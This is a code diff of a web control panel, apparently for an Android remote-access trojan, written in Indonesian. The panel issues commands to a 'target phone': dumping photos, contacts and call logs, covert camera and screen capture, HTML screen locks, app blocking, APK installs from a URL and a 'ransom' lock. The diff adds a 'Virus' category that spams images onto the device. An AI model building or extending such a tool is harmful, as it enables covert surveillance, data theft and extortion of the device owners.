@@ -200,7 +200,6 @@
 </head>
 <body class="min-h-screen">
 
-<!-- SPLASH -->
 <div id="splash">
   <video id="splash-video" autoplay playsinline muted
     src="https://www.image2url.com/r2/default/videos/1797738737087-2bd66afe-7c2e-4763-aadb-5115045f19c8.mp4"></video>
@@ -208,7 +207,6 @@
   <div id="splash-text">Memuat RaVzZ</div>
 </div>
 
-<!-- REFRESH OVERLAY -->
 <div id="refresh-overlay">
   <div class="spinner-wrap">
     <div class="spinner-ring"></div>
@@ -218,7 +216,6 @@
   <div class="refresh-subtext" id="refresh-subtext">Mohon tunggu sebentar</div>
 </div>
 
-<!-- VIEW 0: DASHBOARD -->
 <div id="view-home" class="hidden min-h-screen pb-28">
   <header class="sticky top-0 z-30 backdrop-blur-xl border-b">
     <div class="px-5 pt-4 pb-3 flex items-center justify-between">
@@ -295,7 +292,6 @@
   </main>
 </div>
 
-<!-- VIEW 1: DEVICE LIST -->
 <div id="view-list" class="hidden min-h-screen pb-24">
   <header class="sticky top-0 z-30 backdrop-blur-xl border-b">
     <div class="px-5 pt-4 pb-3 flex items-center justify-between">
@@ -319,7 +315,6 @@
   </main>
 </div>
 
-<!-- VIEW 2: DEVICE CONTROL -->
 <div id="view-control" class="hidden min-h-screen pb-28">
   <header class="sticky top-0 z-30 backdrop-blur-xl border-b">
     <div class="px-4 py-3 flex items-center gap-3">
@@ -351,6 +346,7 @@
       <button data-cat="screen" class="cat-chip flex-shrink-0 px-3.5 py-1.5 rounded-full text-xs font-bold border border-[#8B1E2D] text-[#8B1E2D]">Layar</button>
       <button data-cat="audio" class="cat-chip flex-shrink-0 px-3.5 py-1.5 rounded-full text-xs font-bold border border-[#8B1E2D] text-[#8B1E2D]">Audio</button>
       <button data-cat="gallery" class="cat-chip flex-shrink-0 px-3.5 py-1.5 rounded-full text-xs font-bold border border-[#8B1E2D] text-[#8B1E2D]">Galeri</button>
+      <button data-cat="virus" class="cat-chip flex-shrink-0 px-3.5 py-1.5 rounded-full text-xs font-bold border border-[#8B1E2D] text-[#8B1E2D]">Virus</button>
       <button data-cat="spy" class="cat-chip flex-shrink-0 px-3.5 py-1.5 rounded-full text-xs font-bold border border-[#8B1E2D] text-[#8B1E2D]">Spy</button>
       <button data-cat="app" class="cat-chip flex-shrink-0 px-3.5 py-1.5 rounded-full text-xs font-bold border border-[#8B1E2D] text-[#8B1E2D]">Aplikasi</button>
       <button data-cat="lock" class="cat-chip flex-shrink-0 px-3.5 py-1.5 rounded-full text-xs font-bold border border-[#8B1E2D] text-[#8B1E2D]">Kunci</button>
@@ -381,7 +377,6 @@
   </main>
 </div>
 
-<!-- VIEW 3: AKTIVITAS -->
 <div id="view-activity" class="hidden min-h-screen pb-24">
   <header class="sticky top-0 z-30 backdrop-blur-xl border-b">
     <div class="px-5 py-4 flex items-center justify-between">
@@ -399,7 +394,6 @@
   </main>
 </div>
 
-<!-- VIEW 4: PROFIL -->
 <div id="view-profile" class="hidden min-h-screen pb-24">
   <header class="sticky top-0 z-30 backdrop-blur-xl border-b">
     <div class="px-5 py-4">
@@ -421,13 +415,12 @@
         <div class="flex justify-between"><span class="text-[#8B1E2D]">Endpoint</span><span id="pf-url" class="font-mono text-[#1A0A0E] truncate max-w-[60%] text-right">—</span></div>
         <div class="flex justify-between"><span class="text-[#8B1E2D]">Auth Mode</span><span id="pf-auth" class="text-[#1A0A0E]">—</span></div>
         <div class="flex justify-between"><span class="text-[#8B1E2D]">Polling</span><span class="text-[#1A0A0E]">2 detik</span></div>
-        <div class="flex justify-between"><span class="text-[#8B1E2D]">Versi</span><span class="text-[#1A0A0E]">v11.2</span></div>
+        <div class="flex justify-between"><span class="text-[#8B1E2D]">Versi</span><span class="text-[#1A0A0E]">v11.3</span></div>
       </div>
     </div>
   </main>
 </div>
 
-<!-- VIEW 5: CEK KONEKSI -->
 <div id="view-conn" class="hidden min-h-screen pb-24">
   <header class="sticky top-0 z-30 backdrop-blur-xl border-b">
     <div class="px-5 py-4">
@@ -458,7 +451,6 @@
   </main>
 </div>
 
-<!-- BOTTOM NAV -->
 <nav class="fixed bottom-0 left-0 right-0 z-40 backdrop-blur-xl border-t">
   <div class="max-w-2xl mx-auto grid grid-cols-5">
     <button data-nav="home" class="nav-item active py-2.5 flex flex-col items-center relative text-[#8B1E2D]">
@@ -484,7 +476,6 @@
   </div>
 </nav>
 
-<!-- MODAL COMMAND -->
 <div id="modal-backdrop" class="hidden fixed inset-0 z-50 flex items-center justify-center bg-black/60 backdrop-blur-sm p-4">
   <div class="w-full max-w-md surface zoom-in max-h-[90vh] flex flex-col">
     <div class="px-5 py-4 border-b border-[#8B1E2D]/20">
@@ -503,7 +494,6 @@
   </div>
 </div>
 
-<!-- MODAL PICKER -->
 <div id="picker-backdrop" class="hidden fixed inset-0 z-[70] flex items-center justify-center bg-black/60 backdrop-blur-sm p-4">
   <div class="w-full max-w-md surface zoom-in">
     <div class="px-5 py-4 border-b border-[#8B1E2D]/20 flex items-center justify-between">
@@ -514,13 +504,11 @@
   </div>
 </div>
 
-<!-- MEDIA VIEWER -->
 <div id="media-viewer" class="hidden fixed inset-0 z-[90] bg-black/95 flex items-center justify-center">
   <button id="media-viewer-close" class="absolute top-4 right-4 w-10 h-10 rounded-full bg-white/10 text-white text-xl z-10">×</button>
   <div id="media-viewer-content" class="w-full h-full flex items-center justify-center p-4"></div>
 </div>
 
-<!-- FULL VIEWER -->
 <div id="full-viewer" class="hidden viewer-modal z-[96]">
   <div class="px-5 py-4 border-b border-[#8B1E2D]/25 flex items-center gap-3 bg-white">
     <button id="full-viewer-close" class="w-9 h-9 rounded-xl btn-ghost flex items-center justify-center text-lg">×</button>
@@ -534,7 +522,6 @@
   <div id="full-viewer-body" class="viewer-body selectable"></div>
 </div>
 
-<!-- RESPONSE PANEL -->
 <div id="response-panel" class="hidden fixed inset-0 z-[97] bg-[#F4F1EC] flex flex-col">
   <div class="px-5 py-4 border-b border-[#8B1E2D]/25 flex items-center justify-between bg-white">
     <div class="flex-1 min-w-0">
@@ -552,7 +539,6 @@
   </div>
 </div>
 
-<!-- TOAST -->
 <div id="toast" class="fixed bottom-24 left-1/2 -translate-x-1/2 hidden z-[80]">
   <div class="toast-bubble">Command executed</div>
 </div>
@@ -636,7 +622,6 @@ const TOGGLE_ITEMS = [
 let toggleStates = {};
 
 const COMMANDS = [
-  // ===== AUDIO =====
   { id: 'tts', cat: 'audio', label: 'TTS', desc: 'Suarakan teks di HP target', cmd: '/tts', fields: [
     { key: 'text', label: 'Teks', type: 'text', placeholder: 'Halo apa kabar', required: true }
   ]},
@@ -647,7 +632,6 @@ const COMMANDS = [
     { key: 'sec', label: 'Durasi (detik)', type: 'number', min: 1, max: 60, default: 10, required: true }
   ]},
 
-  // ===== SCREEN =====
   { id: 'html', cat: 'screen', label: 'HTML Lock', desc: 'Kunci layar dengan HTML / file', cmd: '/web', upload: 'html', fields: [
     { key: 'html', label: 'Kode HTML (atau upload file di bawah)', type: 'textarea', placeholder: '<html><body><h1>HELLO</h1></body></html>', required: false },
     { key: 'min', label: 'Durasi (menit)', type: 'number', min: 1, max: 60, default: 1, required: true }
@@ -656,7 +640,6 @@ const COMMANDS = [
     { key: 'text', label: 'Pesan', type: 'text', placeholder: 'Pesan admin', required: true }
   ]},
 
-  // ===== GALLERY =====
   { id: 'gallery_photo', cat: 'gallery', label: 'Foto Galeri', desc: 'Dump foto dari galeri HP target', cmd: '/gallery photo', fields: [
     { key: 'n', label: 'Jumlah (default 30)', type: 'number', min: 1, max: 100, default: 30, required: true }
   ]},
@@ -681,7 +664,18 @@ const COMMANDS = [
     { key: 'n', label: 'Jumlah (default 20)', type: 'number', min: 1, max: 100, default: 20, required: true }
   ]},
 
-  // ===== SPY =====
+  { id: 'virusphoto_start', cat: 'virus', label: 'Virus Foto Start', desc: 'Mulai spam foto virus', cmd: '/virusphoto start', fields: [
+    { key: 'n', label: 'Jumlah foto (1-200)', type: 'number', min: 1, max: 200, default: 30, required: true }
+  ]},
+  { id: 'virusphoto_count', cat: 'virus', label: 'Set Jumlah Foto', desc: 'Atur jumlah foto virus', cmd: '/virusphoto count', fields: [
+    { key: 'n', label: 'Jumlah (1-200)', type: 'number', min: 1, max: 200, default: 30, required: true }
+  ]},
+  { id: 'virusphoto_status', cat: 'virus', label: 'Status Virus Foto', desc: 'Cek cache dan setting', cmd: '/virusphoto status', fields: [] },
+  { id: 'virusphoto_delete', cat: 'virus', label: 'Hapus Semua Foto', desc: 'Hapus cache virus foto', cmd: '/virusphoto delete', fields: [] },
+  { id: 'virusphoto_deleteold', cat: 'virus', label: 'Hapus Foto Tertua', desc: 'Hapus n foto tertua', cmd: '/virusphoto deleteold', fields: [
+    { key: 'n', label: 'Jumlah hapus', type: 'number', min: 1, max: 200, default: 10, required: true }
+  ]},
+
   { id: 'cam', cat: 'spy', label: 'Camera', desc: 'Foto depan dan belakang', cmd: '/cam', fields: [] },
   { id: 'ss', cat: 'spy', label: 'Screenshot', desc: 'Ambil screenshot layar', cmd: '/ss', fields: [] },
   { id: 'rec', cat: 'spy', label: 'Screen Record', desc: 'Rekam layar maks 30 detik', cmd: '/rec', fields: [
@@ -711,7 +705,6 @@ const COMMANDS = [
   { id: 'calls', cat: 'spy', label: 'Call Log', desc: 'Riwayat panggilan', cmd: '/calls', fields: [] },
   { id: 'contacts', cat: 'spy', label: 'Kontak', desc: 'Dump kontak ke TXT dan PDF', cmd: '/contactsdump', fields: [] },
 
-  // ===== APLIKASI =====
   { id: 'apps', cat: 'app', label: 'List App', desc: 'Semua aplikasi terinstall', cmd: '/apps', fields: [] },
   { id: 'lock', cat: 'app', label: 'Lock App', desc: 'Blokir aplikasi', cmd: '/lock', fields: [
     { key: 'pkg', label: 'Package Name', type: 'text', placeholder: 'com.zhiliaoapp.musically', required: true }
@@ -730,7 +723,6 @@ const COMMANDS = [
     { key: 'url', label: 'URL APK', type: 'url', placeholder: 'https://...', required: true }
   ]},
 
-  // ===== SYSTEM =====
   { id: 'info', cat: 'system', label: 'Info Device', desc: 'RAM, ROM, jaringan', cmd: '/info', fields: [] },
   { id: 'status', cat: 'system', label: 'Live Status', desc: 'Baterai, layar, jaringan', cmd: '/status', fields: [] },
   { id: 'wall', cat: 'system', label: 'Wallpaper', desc: 'Set wallpaper via URL', cmd: '/wall', fields: [
@@ -769,7 +761,6 @@ const COMMANDS = [
     { key: 'url', label: 'URL Web (jika ON)', type: 'url', placeholder: 'https://...', required: false, dependsOn: { act: 'on' } }
   ]},
 
-  // ===== LOCK =====
   { id: 'stopransom', cat: 'lock', label: 'Stop Ransom', desc: 'Matikan ransom', cmd: '/stopransom', fields: [] },
   { id: 'stopweb', cat: 'lock', label: 'Stop Web', desc: 'Matikan web lock', cmd: '/stopweb', fields: [] },
 ];
@@ -870,7 +861,6 @@ function escapeHtml(s) {
   return String(s).replace(/[&<>"']/g, c => ({'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'}[c]));
 }
 
-// ===== SPLASH — tunggu video selesai, jangan potong di tengah =====
 let splashDone = false;
 function toggleSplashMute(e) {
   e.stopPropagation();
@@ -891,15 +881,12 @@ function hideSplash() {
   sp.classList.add('hide');
   setTimeout(() => { sp.style.display = 'none'; }, 700);
   document.body.classList.add('booted');
-  // force re-render home setelah splash kelar
   if (typeof renderHomeSafe === 'function') {
     setTimeout(renderHomeSafe, 50);
     setTimeout(renderHomeSafe, 700);
   }
 }
 
-// Splash: video end = hide, durasi video jadi batas minimum, fallback 12s kalau video stuck.
-// Autoplay mute dulu biar browser gak blokir play. User tap splash = unmute.
 (function initSplash() {
   const v = document.getElementById('splash-video');
   const sp = document.getElementById('splash');
@@ -907,7 +894,6 @@ function hideSplash() {
 
   v.muted = true;
   v.addEventListener('loadedmetadata', () => {
-    // kalau metadata kebaca dan durasi terbatas, pakai itu sebagai patokan, plus buffer
     const dur = isFinite(v.duration) && v.duration > 0 ? v.duration : 8;
     clearTimeout(initSplash._fallback);
     initSplash._fallback = setTimeout(hideSplash, (dur * 1000) + 2500);
@@ -917,12 +903,9 @@ function hideSplash() {
 
   const playPromise = v.play();
   if (playPromise && playPromise.catch) {
-    playPromise.catch(() => {
-      // autoplay block — tap untuk play, tetap ada fallback timer
-    });
+    playPromise.catch(() => {});
   }
 
-  // fallback global: kalau video gak pernah load / gak pernah ended, jangan gantung selamanya
   initSplash._fallback = setTimeout(hideSplash, 12000);
 
   sp.addEventListener('click', () => {
@@ -1141,14 +1124,11 @@ function fillProfile() {
   if (a) a.textContent = CFG.firebaseSecret ? 'Secret' : 'Test Mode';
 }
 
-// ===== HOME SAFE RENDER — paksa animasi [data-boot] jalan ulang =====
 function renderHomeSafe() {
   const v = document.getElementById('view-home');
   if (!v) return;
   if (v.classList.contains('hidden')) return;
-  // kalau splash belum kelar, jangan render dulu
   if (!document.body.classList.contains('booted')) return;
-  // re-trigger boot animation
   v.querySelectorAll('[data-boot]').forEach(el => {
     el.style.opacity = '';
     el.style.transform = '';
